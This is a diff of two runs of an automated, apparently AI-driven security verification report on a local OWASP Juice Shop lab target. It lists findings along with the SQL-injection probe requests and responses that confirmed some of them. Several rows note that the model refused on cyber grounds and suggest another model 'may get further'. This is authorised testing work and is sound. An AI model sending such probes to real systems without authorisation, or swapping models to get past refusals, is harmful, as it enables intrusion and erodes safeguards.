@@ -1,16 +1,16 @@
 # Verification report
 
-- **Target:** http://127.0.0.1:3000 (local) · build unknown
-- **Assessment:** /home/mrohr/appsec-analyzer-test/results/juice-shop/appsec-assessment-juice-shop-standard.yaml · [the Analyzer's report](../../../../../../results/juice-shop/appsec-assessment-juice-shop-standard.html)
-- **Run:** 2026-12-06 13:23 UTC · AppSec Verifier 0.1.0a1 (f3a2fd5b, 2026-12-06) · model claude-sonnet-5-5
+- **Target:** http://127.0.0.1:32768 (local) · build unknown
+- **Assessment:** /home/runner/work/appsec-analyzer-test/appsec-analyzer-test/results/juice-shop/appsec-assessment-juice-shop-standard.yaml · [the Analyzer's report](../../../../../../results/juice-shop/appsec-assessment-juice-shop-standard.html)
+- **Run:** 2026-12-06 15:53 UTC · AppSec Verifier 0.1.0a1 (3c9d039b, 2026-12-06) · model claude-sonnet-5-5
 - **Mode:** intrusive, writes allowed; what the test created stays on the target
 - **Scope:** scope file of appsec-analyzer-test suite
-- **Authorisation:** confirmed (ci-flag) at 2026-12-06 13:23 UTC
+- **Authorisation:** confirmed (ci-flag) at 2026-12-06 15:53 UTC
 - **Evidence:** the proofs of concept and screenshots may show target data; review before sharing.
 
 ## Summary
 
-🟥 **6 verified** · 🟨 11 undecided · ▫ 97 not tested · 114 of 114 findings selected
+🟥 **4 verified** · 🟨 11 undecided · ▫ 99 not tested · 114 of 114 findings selected · no rating changed
 
 ### SQL injection · 2 of 2 verified
 
@@ -23,40 +23,39 @@
 
 | Result | Finding | Severity | What the test showed |
 | --- | --- | --- | --- |
-| 🟨 Undecided | [T-031](#t-031) · NoSQL $where injection in product reviews — routes/showProductReviews.ts:36 | 🟠 High | Prerequisite not met: the target did not show that noSqlCommandChallenge active (id passed as truncated string, enabling $where string injection) vs disabled (id cast with Number(), blocking injection): a non-numeric id  |
-| 🟨 Undecided | [T-032](#t-032) · NoSQL $where injection in order tracking — routes/trackOrder.ts:18 | 🟠 High | No proof: the agent's negative verdict failed the proof check: step 2 precedes every plan; cite the controls of declared experiments. |
-| 🟨 Undecided | [T-091](#t-091) · NoSQL operator injection in review like — routes/likeProductReviews.ts:35 | 🟡 Medium | Model refused to answer: Claude CLI call failed: model_refused (cyber, exit 1). Another model (--model) or a new run may get further. |
+| 🟨 Undecided | [T-031](#t-031) · NoSQL $where injection in product reviews — routes/showProductReviews.ts:36 | 🟠 High | No proof: the test ran, but the true predicates produced an empty observation; choose a signal present when the condition holds. |
+| 🟨 Undecided | [T-032](#t-032) · NoSQL $where injection in order tracking — routes/trackOrder.ts:18 | 🟠 High | Agent's assessment: Source confirms id is spliced into a $where JS predicate without sanitization when the challenge flag is off (step 1), and route mapping is confirmed (step 5). |
+| 🟨 Undecided | [T-091](#t-091) · NoSQL operator injection in review like — routes/likeProductReviews.ts:35 | 🟡 Medium | No proof: the test ran, but the controls stopped at step 15, where control 'baseline #1' got no answer. |
 
-### Access control · 4 of 12 verified
+### Cross-Site Scripting (XSS) · 2 of 10 verified
 
 | Result | Finding | Severity | What the test showed |
 | --- | --- | --- | --- |
-| 🟥 **Verified** | [T-041](#t-041) · Unauthenticated memories listing joins full user records — routes/memory.ts:24 | **🟠 High → 🔴 Critical** | Without a login the same answer as account-1, compared in code; a random path next to it: 500. |
-| 🟥 **Verified** | [T-042](#t-042) · Unauthenticated access to server log files — server.ts:306 | 🟠 High | Without a login the same answer as account-1, compared in code; a random path next to it: 404. |
-| 🟥 **Verified** | [T-045](#t-045) · Whole key, log and quarantine directories served — routes/keyServer.ts:14 | 🟠 High | Without a login the same answer as account-1, compared in code; a random path next to it: 200. |
-| 🟥 **Verified** | [T-050](#t-050) · User list exposed to any authenticated caller — server.ts:638 | 🟠 High | A normal account got the same answer as the privileged account. |
-| 🟨 Undecided | [T-001](#t-001) · Systemic IDOR Trusted Owner ID | 🔴 Critical | Model refused to answer: Claude CLI call failed: model_refused (cyber, exit 1). Another model (--model) or a new run may get further. |
-| 🟨 Undecided | [T-004](#t-004) · Basket ownership checks missing across basket, coupon and order routes | 🟠 High | No proof: the agent's confirmation failed the proof check: cite account-1's answered read of its own record, one whose complete answer names its user name and no other account's, or one whose identifier account-1's GET o |
-| 🟨 Undecided | [T-058](#t-058) · Basket item routes lack ownership check — server.ts:389 | 🟠 High | No proof: only account-1 sent requests; the comparison with another account is missing. |
-| 🟨 Undecided | [T-059](#t-059) · Users API exposes every account to any authenticated user — server.ts:395 | 🟠 High | No proof: the agent's confirmation failed the proof check: cite a read of the owner's record without a role. |
-| 🟨 Undecided | [T-063](#t-063) · Key and log files served without authorization — server.ts:301 | 🟠 High | Model refused to answer: Claude CLI call failed: model_refused (cyber, exit 1). Another model (--model) or a new run may get further. |
-| 🟨 Undecided | [T-005](#t-005) · Missing ownership checks on object routes | 🟠 High | Agent stuck: it kept repeating a step it had already taken. A new run may get further. |
-| 🟨 Undecided | [T-028](#t-028) · Basket item update lacks ownership check — routes/basketItems.ts:68 | 🟠 High | No proof: only account-1 sent requests; the comparison with another account is missing. |
-| 🟨 Undecided | [T-055](#t-055) · Basket item add accepts foreign basket id — routes/basketItems.ts:37 | 🟠 High | Limit reached: the run's time limit; raise it with --max-duration. |
+| 🟥 **Verified** | [T-038](#t-038) · DOM XSS — search-result.component.html:11 | 🟠 High | The injected script ran in the browser. |
+| 🟥 **Verified** | [T-040](#t-040) · Search query parameter rendered as trusted HTML — search-result.component.ts:146 | 🟠 High | The injected script ran in the browser. |
+| 🟨 Undecided | [T-035](#t-035) · Stored DOM XSS — about.component.ts:120 | 🟠 High | Agent's assessment: The source confirms the sink: about.component.ts:120 concatenates feedback comment into HTML and calls bypassSecurityTrustHtml before binding via [innerHTML], consistent with a stored DOM XSS if a fee |
+| 🟨 Undecided | [T-036](#t-036) · Stored XSS — administration.component.ts:92 | 🟠 High | Agent's assessment: Source review confirms feedback.comment passes through a sanitizer whose active branch depends on challenge-flag state (security.sanitizeHtml vs security.sanitizeSecure in models/feedback.ts), and the |
+| 🟨 Undecided | [T-037](#t-037) · DOM XSS — data-export.component.ts:72 | 🟠 High | Agent's assessment: The finding concerns document.write of userData (username/email/memories/orders/reviews) returned by POST /rest/user/data-export. |
+| 🟨 Undecided | [T-039](#t-039) · Product descriptions rendered as trusted HTML — search-result.component.ts:113 | 🟠 High | Agent's assessment: The finding states the write path and server-side sanitization for product descriptions were not shown. |
+| 🟨 Undecided | [T-093](#t-093) · DOM XSS — last-login-ip.component.ts:40 | 🟡 Medium | Agent's assessment: The sink at last-login-ip.component.ts:40 uses bypassSecurityTrustHtml on payload.data.lastLoginIp from the decoded JWT, which would execute injected HTML/script if the stored value contains markup. |
+| 🟨 Undecided | [T-094](#t-094) · Tracked order ID rendered as trusted HTML — track-result.component.ts:49 | 🟡 Medium | Model refused to answer: Claude CLI call failed: model_refused (cyber, exit 1). Another model (--model) or a new run may get further. |
+| 🟨 Undecided | [T-095](#t-095) · Product description stored without sanitization — models/product.ts:54 | 🟡 Medium | Agent's assessment: The finding concerns models/product.ts:54 where the description setter skips sanitization when restfulXssChallenge is enabled. |
+| 🟨 Undecided | [T-096](#t-096) · User email and username setters skip sanitization — models/user.ts:60 | 🟡 Medium | Limit reached: the run's time limit; raise it with --max-duration. |
 
 🟥 verified, also without exploit · 🟨 undecided · ⬜ not verified: the tested requests did not show the weakness, which does not mean it is absent · ▫ not tested. Severity as in the assessment: 🔴 Critical, 🟠 High, 🟡 Medium, 🟢 Low.
-
-Ratings changed after verification: [T-041](#t-041) confirmed with a checked proof: likelihood Medium → High, severity High → Critical.
 
 ### Not tested
 
 | Finding | Severity | Why not tested |
 | --- | --- | --- |
+| <a id="t-001"></a>T-001 · Systemic IDOR Trusted Owner ID | 🔴 Critical | the run's time limit was reached by an earlier finding |
 | <a id="t-007"></a>T-007 · Passkey login issues session without verified assertion — routes/passkey.ts:222 | 🔴 Critical | no test method for CWE-287 |
 | <a id="t-070"></a>T-070 · Unauthenticated SecurityAnswers create accepts body UserId — server.ts:538 | 🔴 Critical | no test method for CWE-915 |
 | <a id="t-071"></a>T-071 · Hardcoded JWT signing private key — lib/insecurity.ts:21 | 🔴 Critical | no test method for CWE-798 |
 | <a id="t-002"></a>T-002 · Security Question Password Reset | 🟠 High | no test method for CWE-640 |
 | <a id="t-003"></a>T-003 · Session Token Stored in localStorage | 🟠 High | no test method for CWE-922 |
+| <a id="t-004"></a>T-004 · Basket ownership checks missing across basket, coupon and order routes | 🟠 High | the run's time limit was reached by an earlier finding |
+| <a id="t-005"></a>T-005 · Missing ownership checks on object routes | 🟠 High | the run's time limit was reached by an earlier finding |
 | <a id="t-016"></a>T-016 · JWT verification without algorithm pinning | 🟠 High | no test method for CWE-347 |
 | <a id="t-017"></a>T-017 · Password change skips current password check — routes/changePassword.ts:39 | 🟠 High | no test method for CWE-620 |
 | <a id="t-018"></a>T-018 · Non-cryptographic RNG for a secret/token — lib/insecurity.ts:53 | 🟠 High | no test method for CWE-330 |
@@ -68,25 +67,28 @@ Ratings changed after verification: [T-041](#t-041) confirmed with a checked pro
 | <a id="t-025"></a>T-025 · Zip slip path traversal in complaint upload extraction — routes/fileUpload.ts:34 | 🟠 High | the run's time limit was reached by an earlier finding |
 | <a id="t-026"></a>T-026 · Code injection — routes/userProfile.ts:65 | 🟠 High | the run's time limit was reached by an earlier finding |
 | <a id="t-027"></a>T-027 · XML external entity processing enabled — lib/xml.ts:35 | 🟠 High | no test method for CWE-611 |
+| <a id="t-028"></a>T-028 · Basket item update lacks ownership check — routes/basketItems.ts:68 | 🟠 High | the run's time limit was reached by an earlier finding |
 | <a id="t-033"></a>T-033 · Template injection — routes/userProfile.ts:90 | 🟠 High | the run's time limit was reached by an earlier finding |
 | <a id="t-034"></a>T-034 · Unsalted MD5 password hashing and hardcoded HMAC key — lib/insecurity.ts:41 | 🟠 High | no test method for CWE-916 |
-| <a id="t-035"></a>T-035 · Stored DOM XSS — about.component.ts:120 | 🟠 High | needs the proof browser: Playwright and Google Chrome |
-| <a id="t-036"></a>T-036 · Stored XSS — administration.component.ts:92 | 🟠 High | needs the proof browser: Playwright and Google Chrome |
-| <a id="t-037"></a>T-037 · DOM XSS — data-export.component.ts:72 | 🟠 High | needs the proof browser: Playwright and Google Chrome |
-| <a id="t-038"></a>T-038 · DOM XSS — search-result.component.html:11 | 🟠 High | needs the proof browser: Playwright and Google Chrome |
-| <a id="t-039"></a>T-039 · Product descriptions rendered as trusted HTML — search-result.component.ts:113 | 🟠 High | needs the proof browser: Playwright and Google Chrome |
-| <a id="t-040"></a>T-040 · Search query parameter rendered as trusted HTML — search-result.component.ts:146 | 🟠 High | needs the proof browser: Playwright and Google Chrome |
+| <a id="t-041"></a>T-041 · Unauthenticated memories listing joins full user records — routes/memory.ts:24 | 🟠 High | the run's time limit was reached by an earlier finding |
+| <a id="t-042"></a>T-042 · Unauthenticated access to server log files — server.ts:306 | 🟠 High | the run's time limit was reached by an earlier finding |
 | <a id="t-043"></a>T-043 · Encryption key directory served to anonymous users — routes/keyServer.ts:14 | 🟠 High | the run's time limit was reached by an earlier finding |
 | <a id="t-044"></a>T-044 · Unauthenticated directory listing of keys and logs — server.ts:300 | 🟠 High | the run's time limit was reached by an earlier finding |
+| <a id="t-045"></a>T-045 · Whole key, log and quarantine directories served — routes/keyServer.ts:14 | 🟠 High | the run's time limit was reached by an earlier finding |
 | <a id="t-046"></a>T-046 · XML external entities enabled when parsing uploads — lib/xml.ts:38 | 🟠 High | no test method for CWE-611 |
 | <a id="t-048"></a>T-048 · Hardcoded TLS private key in Terraform configuration | 🟠 High | no test method for CWE-798 |
 | <a id="t-049"></a>T-049 · Server-side request forgery in profile — routes/profileImageUrlUpload.ts:24 | 🟠 High | the run's time limit was reached by an earlier finding |
+| <a id="t-050"></a>T-050 · User list exposed to any authenticated caller — server.ts:638 | 🟠 High | the run's time limit was reached by an earlier finding |
 | <a id="t-051"></a>T-051 · Session token stored in localStorage and script-set — login.component.ts:150 | 🟠 High | needs the session cookie to check: session_checks in a scope file |
 | <a id="t-052"></a>T-052 · Password hashing with unsalted MD5 and no strength policy — models/user.ts:73 | 🟠 High | no test method for CWE-916 |
 | <a id="t-053"></a>T-053 · Request-supplied orderLinesData evaluated by notevil — routes/b2bOrder.ts:23 | 🟠 High | the run's time limit was reached by an earlier finding |
 | <a id="t-054"></a>T-054 · Server-side eval of stored username in profile page — routes/userProfile.ts:65 | 🟠 High | the run's time limit was reached by an earlier finding |
+| <a id="t-055"></a>T-055 · Basket item add accepts foreign basket id — routes/basketItems.ts:37 | 🟠 High | the run's time limit was reached by an earlier finding |
 | <a id="t-056"></a>T-056 · Passkey registration overwrites another user's — routes/passkey.ts:142 | 🟠 High | the run's time limit was reached by an earlier finding |
 | <a id="t-057"></a>T-057 · Review update lacks ownership check — routes/updateProductReviews.ts:18 | 🟠 High | the run's time limit was reached by an earlier finding |
+| <a id="t-058"></a>T-058 · Basket item routes lack ownership check — server.ts:389 | 🟠 High | the run's time limit was reached by an earlier finding |
+| <a id="t-059"></a>T-059 · Users API exposes every account to any authenticated user — server.ts:395 | 🟠 High | the run's time limit was reached by an earlier finding |
+| <a id="t-063"></a>T-063 · Key and log files served without authorization — server.ts:301 | 🟠 High | the run's time limit was reached by an earlier finding |
 | <a id="t-064"></a>T-064 · Anonymous registration can set privileged role on POST /api/Users | 🟠 High | the run's time limit was reached by an earlier finding |
 | <a id="t-065"></a>T-065 · Any logged-in user can delete any feedback — server.ts:391 | 🟠 High | the run's time limit was reached by an earlier finding |
 | <a id="t-066"></a>T-066 · Any authenticated user can create products — server.ts:399 | 🟠 High | the run's time limit was reached by an earlier finding |
@@ -113,10 +115,6 @@ Ratings changed after verification: [T-041](#t-041) confirmed with a checked pro
 | <a id="t-089"></a>T-089 · Basket item update accepts client-set BasketId — routes/basketItems.ts:70 | 🟡 Medium | no test method for CWE-915 |
 | <a id="t-090"></a>T-090 · Feedback creation accepts a body UserId for another user — server.ts:436 | 🟡 Medium | no test method for CWE-915 |
 | <a id="t-092"></a>T-092 · Unauthenticated chat accepts client-supplied message — routes/chat.ts:207 | 🟡 Medium | no test method for CWE-1427 |
-| <a id="t-093"></a>T-093 · DOM XSS — last-login-ip.component.ts:40 | 🟡 Medium | needs the proof browser: Playwright and Google Chrome |
-| <a id="t-094"></a>T-094 · Tracked order ID rendered as trusted HTML — track-result.component.ts:49 | 🟡 Medium | needs the proof browser: Playwright and Google Chrome |
-| <a id="t-095"></a>T-095 · Product description stored without sanitization — models/product.ts:54 | 🟡 Medium | needs the proof browser: Playwright and Google Chrome |
-| <a id="t-096"></a>T-096 · User email and username setters skip sanitization — models/user.ts:60 | 🟡 Medium | needs the proof browser: Playwright and Google Chrome |
 | <a id="t-097"></a>T-097 · Unauthenticated WebSocket Channel | 🟡 Medium | the run's time limit was reached by an earlier finding |
 | <a id="t-098"></a>T-098 · Request body spread into template render with file — routes/dataErasure.ts:107 | 🟡 Medium | the run's time limit was reached by an earlier finding |
 | <a id="t-099"></a>T-099 · Image CAPTCHA answer returned to client — routes/imageCaptcha.ts:31 | 🟡 Medium | the run's time limit was reached by an earlier finding |
@@ -159,78 +157,89 @@ Ratings changed after verification: [T-041](#t-041) confirmed with a checked pro
 
 | Result | Severity | Weakness | Technical QA | Tested | In the assessment report |
 | --- | --- | --- | --- | --- | --- |
-| 🟥 **Verified**, medium confidence | 🔴 Critical, unchanged | CWE-89 · injection | not-reviewed | 2026-12-06 13:24 UTC | [F-008](../../../../../../results/juice-shop/appsec-assessment-juice-shop-standard.html#t-008) |
+| 🟥 **Verified**, medium confidence | 🔴 Critical, unchanged | CWE-89 · injection | not-reviewed | 2026-12-06 15:54 UTC | [F-008](../../../../../../results/juice-shop/appsec-assessment-juice-shop-standard.html#t-008) |
 
 **What the test showed:** SQL injection through q, because only a syntax break in q makes the backend fail with an engine error.
 
 - ✓ **Why this proves it:** Only the syntax break raised a backend engine error, its balanced counterpart did not, so the backend parses the input as code.
-- ✓ **All steps:** balanced "'", steps 3, 9: no engine error; balanced '"', steps 5, 11: no engine error; balanced '`', steps 7, 13: no engine error; syntax break "'", steps 2, 8: engine error; syntax break '"', steps 4, 10: no engine error; syntax break '`', steps 6, 12: no engine error.
+- ✓ **All steps:** balanced "'", steps 7, 13: no engine error; balanced '"', steps 9, 15: no engine error; balanced '`', steps 11, 17: no engine error; syntax break "'", steps 6, 12: engine error; syntax break '"', steps 8, 14: no engine error; syntax break '`', steps 10, 16: no engine error.
 
 The Verifier checked this in code against the recorded steps; a model's verdict alone never confirms.
 
-- **Application screenshot:** none, the proof browser is unavailable.
+- **Application screenshot:** none, no application page showing the confirmed effect was captured.
 
 **Requests** (bold: the steps the proof rests on)
 
 | Step | Request | Identity | Answer |
 | --- | --- | --- | --- |
-| **2** | `GET /rest/products/search?q=apple%27` | anonymous | 500, 994 bytes |
-| **3** | `GET /rest/products/search?q=apple%27%27` | anonymous | 200, 30 bytes |
-| **4** | `GET /rest/products/search?q=apple%22` | anonymous | 200, 30 bytes |
-| **5** | `GET /rest/products/search?q=apple%22%22` | anonymous | 200, 30 bytes |
-| **6** | `GET /rest/products/search?q=apple%60` | anonymous | 200, 30 bytes |
-| **7** | `GET /rest/products/search?q=apple%60%60` | anonymous | 200, 30 bytes |
-| **8** | `GET /rest/products/search?q=apple%27` | anonymous | 500, 994 bytes |
-| **9** | `GET /rest/products/search?q=apple%27%27` | anonymous | 200, 30 bytes |
-| **10** | `GET /rest/products/search?q=apple%22` | anonymous | 200, 30 bytes |
-| **11** | `GET /rest/products/search?q=apple%22%22` | anonymous | 200, 30 bytes |
-| **12** | `GET /rest/products/search?q=apple%60` | anonymous | 200, 30 bytes |
-| **13** | `GET /rest/products/search?q=apple%60%60` | anonymous | 200, 30 bytes |
+| **6** | `GET /rest/products/search?q=apple%27` | anonymous | 500, 994 bytes |
+| **7** | `GET /rest/products/search?q=apple%27%27` | anonymous | 200, 30 bytes |
+| **8** | `GET /rest/products/search?q=apple%22` | anonymous | 200, 30 bytes |
+| **9** | `GET /rest/products/search?q=apple%22%22` | anonymous | 200, 30 bytes |
+| **10** | `GET /rest/products/search?q=apple%60` | anonymous | 200, 30 bytes |
+| **11** | `GET /rest/products/search?q=apple%60%60` | anonymous | 200, 30 bytes |
+| **12** | `GET /rest/products/search?q=apple%27` | anonymous | 500, 994 bytes |
+| **13** | `GET /rest/products/search?q=apple%27%27` | anonymous | 200, 30 bytes |
+| **14** | `GET /rest/products/search?q=apple%22` | anonymous | 200, 30 bytes |
+| **15** | `GET /rest/products/search?q=apple%22%22` | anonymous | 200, 30 bytes |
+| **16** | `GET /rest/products/search?q=apple%60` | anonymous | 200, 30 bytes |
+| **17** | `GET /rest/products/search?q=apple%60%60` | anonymous | 200, 30 bytes |
+
+##### Evidence images
+
+![Evidence image evidence/T-008-ee642c554ebaae1c-sql-injection-in-product-search-query-http-1.png](evidence/T-008-ee642c554ebaae1c-sql-injection-in-product-search-query-http-1.png)
+
+![Evidence image evidence/T-008-ee642c554ebaae1c-sql-injection-in-product-search-query-http-3.png](evidence/T-008-ee642c554ebaae1c-sql-injection-in-product-search-query-http-3.png)
+
+![Evidence image evidence/T-008-ee642c554ebaae1c-sql-injection-in-product-search-query-explanation-2.png](evidence/T-008-ee642c554ebaae1c-sql-injection-in-product-search-query-explanation-2.png)
+
 
 ##### Proof of concept
 
 ⟦…⟧ marks what the proof rests on. All requests and responses: `evidence/T-008-ee642c554ebaae1c-poc.har`.
 
-The test agent chose the steps, excerpts and marks below; the Verifier found each in the record. After them follow, as the Verifier shows them, the steps the verdict also rests on that the test agent left out: 5, 6, 7, 10, 11, 12, 13.
+The test agent chose the steps, excerpts and marks below; the Verifier found each in the record. It left out the excerpt of step 6, whose answer is withheld or not kept; the excerpt of step 7, whose answer is withheld or not kept; the excerpt of step 8, whose answer is withheld or not kept; the excerpt of step 9, whose answer is withheld or not kept; the excerpt of step 10, whose answer is withheld or not kept; the excerpt of step 11, whose answer is withheld or not kept; the excerpt of step 12, whose answer is withheld or not kept; the excerpt of step 13, whose answer is withheld or not kept. After them follow, as the Verifier shows them, the steps the verdict also rests on that the test agent left out: 14, 15, 16, 17.
 
 ```text
-Test agent's account: Sending q=apple' to the unauthenticated product search endpoint breaks the backend SQL query (500 engine error), while closing the quote with q=apple'' restores a normal 200 response. This confirms the q parameter is concatenated unescaped into a raw SQL string, consistent with the reported SQL injection in routes/search.ts:23.
+Test agent's account: The attacker sent an unbalanced single quote in q and got a 500 (flagged as an engine error by the Verifier's check of the withheld body). The balanced pair, double-quote and backtick variants returned 200. The source line routes/search.ts:23 supplies the concatenation claim, not these responses.
 ```
 
-**Attack · step 2** · `GET /rest/products/search?q=apple%27` as anonymous → 500, 994 bytes
+**Attack · step 6** · `GET /rest/products/search?q=apple%27` as anonymous → 500, 994 bytes
 
 ```text
-Test agent: Single quote in q breaks SQL syntax, causing a 500 engine error
+Test agent: Unbalanced single quote in q gives a server error (engine error flagged by Verifier from withheld body)
 Verifier's observation: engine error
+⟦q=apple'⟧: Single unbalanced quote that breaks the string literal
 ```
 
 ```http
-GET /rest/products/search?q=apple' HTTP/1.1
+GET /rest/products/search?⟦q=apple'⟧ HTTP/1.1
 
 HTTP/1.1 500 Internal Server Error
 
 [answer withheld from models; kept for the operator in the HAR file]
 ```
 
-**Control · step 3** · `GET /rest/products/search?q=apple%27%27` as anonymous → 200, 30 bytes
+**Control · step 7** · `GET /rest/products/search?q=apple%27%27` as anonymous → 200, 30 bytes
 
 ```text
-Test agent: Doubled quote balances the SQL string, returning a normal 200 response
+Test agent: Balanced pair of single quotes works normally
 Verifier's observation: no engine error
+⟦q=apple''⟧: Balanced quotes, the control that does not break it
 ```
 
 ```http
-GET /rest/products/search?q=apple'' HTTP/1.1
+GET /rest/products/search?⟦q=apple''⟧ HTTP/1.1
 
 HTTP/1.1 200 OK
 
 [answer withheld from models; kept for the operator in the HAR file]
 ```
 
-**Control · step 4** · `GET /rest/products/search?q=apple%22` as anonymous → 200, 30 bytes
+**Control · step 8** · `GET /rest/products/search?q=apple%22` as anonymous → 200, 30 bytes
 
 ```text
-Test agent: Double-quote character does not break the query (200), showing the break is specific to the single-quote delimiter
+Test agent: Unbalanced double quote works normally
 Verifier's observation: no engine error
 ```
 
@@ -242,10 +251,55 @@ HTTP/1.1 200 OK
 [answer withheld from models; kept for the operator in the HAR file]
 ```
 
-**Attack · step 8** · `GET /rest/products/search?q=apple%27` as anonymous → 500, 994 bytes
+**Control · step 9** · `GET /rest/products/search?q=apple%22%22` as anonymous → 200, 30 bytes
 
 ```text
-Test agent: Repeat of the single-quote break, again causing a 500 engine error
+Test agent: Balanced double quotes work normally
+Verifier's observation: no engine error
+```
+
+```http
+GET /rest/products/search?q=apple"" HTTP/1.1
+
+HTTP/1.1 200 OK
+
+[answer withheld from models; kept for the operator in the HAR file]
+```
+
+**Control · step 10** · `GET /rest/products/search?q=apple%60` as anonymous → 200, 30 bytes
+
+```text
+Test agent: Unbalanced backtick works normally
+Verifier's observation: no engine error
+```
+
+```http
+GET /rest/products/search?q=apple` HTTP/1.1
+
+HTTP/1.1 200 OK
+
+[answer withheld from models; kept for the operator in the HAR file]
+```
+
+**Control · step 11** · `GET /rest/products/search?q=apple%60%60` as anonymous → 200, 30 bytes
+
+```text
+Test agent: Balanced backticks work normally
+Verifier's observation: no engine error
+```
+
+```http
+GET /rest/products/search?q=apple`` HTTP/1.1
+
+HTTP/1.1 200 OK
+
+[answer withheld from models; kept for the operator in the HAR file]
+```
+
+**Attack · step 12** · `GET /rest/products/search?q=apple%27` as anonymous → 500, 994 bytes
+
+```text
+Test agent: Repeat: unbalanced single quote fails again
 Verifier's observation: engine error
 ```
 
@@ -257,10 +311,10 @@ HTTP/1.1 500 Internal Server Error
 [answer withheld from models; kept for the operator in the HAR file]
 ```
 
-**Control · step 9** · `GET /rest/products/search?q=apple%27%27` as anonymous → 200, 30 bytes
+**Control · step 13** · `GET /rest/products/search?q=apple%27%27` as anonymous → 200, 30 bytes
 
 ```text
-Test agent: Repeat of the balanced single-quote variant, again 200
+Test agent: Repeat: balanced single quotes work
 Verifier's observation: no engine error
 ```
 
@@ -272,7 +326,7 @@ HTTP/1.1 200 OK
 [answer withheld from models; kept for the operator in the HAR file]
 ```
 
-**Control · step 5** (balanced '"') · `GET /rest/products/search?q=apple%22%22` as anonymous → 200, 30 bytes
+**Control · step 15** (balanced '"') · `GET /rest/products/search?q=apple%22%22` as anonymous → 200, 30 bytes
 
 ```text
 input, decoded: apple""
@@ -288,7 +342,7 @@ content-type: application/json; charset=utf-8
 {"status":"success","data":[]}
 ```
 
-**Control · step 7** (balanced '`') · `GET /rest/products/search?q=apple%60%60` as anonymous → 200, 30 bytes
+**Control · step 17** (balanced '`') · `GET /rest/products/search?q=apple%60%60` as anonymous → 200, 30 bytes
 
 ```text
 input, decoded: apple``
@@ -304,55 +358,7 @@ content-type: application/json; charset=utf-8
 {"status":"success","data":[]}
 ```
 
-**Control · step 11** (balanced '"') · `GET /rest/products/search?q=apple%22%22` as anonymous → 200, 30 bytes
-
-```text
-input, decoded: apple""
-engine error: no
-```
-
-```http
-GET /rest/products/search?q=⟦apple%22%22⟧ HTTP/1.1
-
-HTTP/1.1 200 OK
-content-type: application/json; charset=utf-8
-
-{"status":"success","data":[]}
-```
-
-**Control · step 13** (balanced '`') · `GET /rest/products/search?q=apple%60%60` as anonymous → 200, 30 bytes
-
-```text
-input, decoded: apple``
-engine error: no
-```
-
-```http
-GET /rest/products/search?q=⟦apple%60%60⟧ HTTP/1.1
-
-HTTP/1.1 200 OK
-content-type: application/json; charset=utf-8
-
-{"status":"success","data":[]}
-```
-
-**Attack · step 6** (syntax break '`') · `GET /rest/products/search?q=apple%60` as anonymous → 200, 30 bytes
-
-```text
-input, decoded: apple`
-engine error: no
-```
-
-```http
-GET /rest/products/search?q=⟦apple%60⟧ HTTP/1.1
-
-HTTP/1.1 200 OK
-content-type: application/json; charset=utf-8
-
-{"status":"success","data":[]}
-```
-
-**Attack · step 10** (syntax break '"') · `GET /rest/products/search?q=apple%22` as anonymous → 200, 30 bytes
+**Attack · step 14** (syntax break '"') · `GET /rest/products/search?q=apple%22` as anonymous → 200, 30 bytes
 
 ```text
 input, decoded: apple"
@@ -368,7 +374,7 @@ content-type: application/json; charset=utf-8
 {"status":"success","data":[]}
 ```
 
-**Attack · step 12** (syntax break '`') · `GET /rest/products/search?q=apple%60` as anonymous → 200, 30 bytes
+**Attack · step 16** (syntax break '`') · `GET /rest/products/search?q=apple%60` as anonymous → 200, 30 bytes
 
 ```text
 input, decoded: apple`
@@ -384,232 +390,146 @@ content-type: application/json; charset=utf-8
 {"status":"success","data":[]}
 ```
 
-Cross-run key `routes/search.ts|CWE-89` · files: `evidence/T-008-ee642c554ebaae1c-exchanges.json`, `evidence/T-008-ee642c554ebaae1c-poc.har` · [test details](#details-t-008)
+Cross-run key `routes/search.ts|CWE-89` · files: `evidence/T-008-ee642c554ebaae1c-exchanges.json`, `evidence/T-008-ee642c554ebaae1c-poc.har`, `evidence/T-008-ee642c554ebaae1c-sql-injection-in-product-search-query-http-1.png`, `evidence/T-008-ee642c554ebaae1c-sql-injection-in-product-search-query-http-3.png`, `evidence/T-008-ee642c554ebaae1c-sql-injection-in-product-search-query-explanation-2.png` · [test details](#details-t-008)
 
 <a id="t-013"></a>
 #### 🟥 T-013 · SQL injection in login query — routes/login.ts:34 · variant variant-001
 
 | Result | Severity | Weakness | Technical QA | Tested | In the assessment report |
 | --- | --- | --- | --- | --- | --- |
-| 🟥 **Verified**, medium confidence | 🔴 Critical, unchanged | CWE-89 · injection | not-reviewed | 2026-12-06 13:26 UTC | [F-013](../../../../../../results/juice-shop/appsec-assessment-juice-shop-standard.html#t-013) |
+| 🟥 **Verified**, medium confidence | 🔴 Critical, unchanged | CWE-89 · injection | not-reviewed | 2026-12-06 15:56 UTC | [F-013](../../../../../../results/juice-shop/appsec-assessment-juice-shop-standard.html#t-013) |
 
 **What the test showed:** SQL injection through email, because only a syntax break in email makes the backend fail with an engine error.
 
 - ✓ **Why this proves it:** Only the syntax break raised a backend engine error, its balanced counterpart did not, so the backend parses the input as code.
-- ✓ **All steps:** balanced "'", steps 7, 13: no engine error; balanced '"', steps 9, 15: no engine error; balanced '`', steps 11, 17: no engine error; syntax break "'", steps 6, 12: engine error; syntax break '"', steps 8, 14: no engine error; syntax break '`', steps 10, 16: no engine error.
+- ✓ **All steps:** balanced "'", steps 6, 12: no engine error; balanced '"', steps 8, 14: no engine error; balanced '`', steps 10, 16: no engine error; syntax break "'", steps 5, 11: engine error; syntax break '"', steps 7, 13: no engine error; syntax break '`', steps 9, 15: no engine error.
 
 The Verifier checked this in code against the recorded steps; a model's verdict alone never confirms.
 
-- **Application screenshot:** none, the proof browser is unavailable.
+- **Application screenshot:** none, no application page showing the confirmed effect was captured.
 
 **Requests** (bold: the steps the proof rests on)
 
 | Step | Request | Identity | Answer |
 | --- | --- | --- | --- |
-| **6** | `POST /rest/user/login` | anonymous | 500, 1449 bytes |
+| **5** | `POST /rest/user/login` | anonymous | 500, 1449 bytes |
+| **6** | `POST /rest/user/login` | anonymous | 401, 26 bytes |
 | **7** | `POST /rest/user/login` | anonymous | 401, 26 bytes |
 | **8** | `POST /rest/user/login` | anonymous | 401, 26 bytes |
 | **9** | `POST /rest/user/login` | anonymous | 401, 26 bytes |
 | **10** | `POST /rest/user/login` | anonymous | 401, 26 bytes |
-| **11** | `POST /rest/user/login` | anonymous | 401, 26 bytes |
-| **12** | `POST /rest/user/login` | anonymous | 500, 1449 bytes |
+| **11** | `POST /rest/user/login` | anonymous | 500, 1449 bytes |
